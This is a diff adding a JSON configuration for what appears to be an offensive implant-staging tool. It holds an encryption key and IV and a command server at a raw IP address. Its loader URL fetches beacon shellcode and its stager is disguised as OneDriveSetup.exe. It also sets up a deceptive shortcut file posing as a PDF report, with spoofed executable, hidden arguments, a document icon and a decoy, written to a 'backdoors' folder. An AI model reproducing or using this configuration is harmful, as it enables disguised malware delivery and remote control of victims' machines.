@@ -1,0 +1,20 @@
+{
+  "key": "1579Ybm8CYGTaoBKlKzNbE7hEZQsuUXY",
+  "iv": "EaWTxtcw3OLOG7mp",
+  "url": "http://172.202.30.12",
+  "imp_id": "AlexTest",
+  "loader_url": "http://172.202.30.12/shellcode/beacon.bin",
+  "stager_url": "http://172.202.30.12/shellcode/OneDriveSetup.exe",
+  "stager_name": "Test",
+  "stager_output": "./backdoors/stagers/",
+  "lnk_tool_path": "/Users/dlewis/tools/lnk-it-up",
+  "lnk_type": "SPOOFEXE_HIDEARGS_DISABLETARGET",
+  "lnk_name": "ActivityReport-0326.pdf.lnk",
+  "lnk_fake_path": "C:\\Users\\Public\\Documents\\ActivityReport.pdf",
+  "lnk_icon": "%WINDIR%\\System32\\imageres.dll",
+  "lnk_icon_index": 4,
+  "lnk_output_dir": "./backdoors/stagers/",
+  "station": "http://172.202.30.12",
+  "lnk_decoy_src": "",
+  "lnk_decoy_name": "ActivityReport.pdf"
+}
